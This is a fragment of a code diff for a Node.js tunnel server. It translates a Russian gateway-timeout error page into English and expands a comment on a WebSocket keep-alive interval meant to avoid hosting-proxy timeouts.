-            if (!res.headersSent) res.status(504).send('<!DOCTYPE html><html><body style="background:#02080d;color:#ff3131;font-family:monospace;padding:40px;text-align:center;"><h2>TUNNEL_GATEWAY_TIMEOUT</h2><p>Устройство оффлайн или не опрашивает сервер.</p></body></html>');
+            if (!res.headersSent) res.status(504).send('<!DOCTYPE html><html><body style="background:#02080d;color:#ff3131;font-family:monospace;padding:40px;text-align:center;"><h2>TUNNEL_GATEWAY_TIMEOUT</h2><p>Device is offline or not polling.</p></body></html>');
         }
     }, 25000);
 });
@@ -905,7 +969,7 @@ const WebSocket = require('ws');
 const server = http.createServer(app);
 const wss = new WebSocket.Server({ server, path: '/ws' });
 
-// 25s Ping/Pong Keep-Alive Interval
+// 25s Ping/Pong Keep-Alive Interval to prevent Render / Railway / Fly.io proxy timeouts
 const wsKeepAliveInterval = setInterval(() => {
     wss.clients.forEach(ws => {
         if (ws.isAlive === false) return ws.terminate();
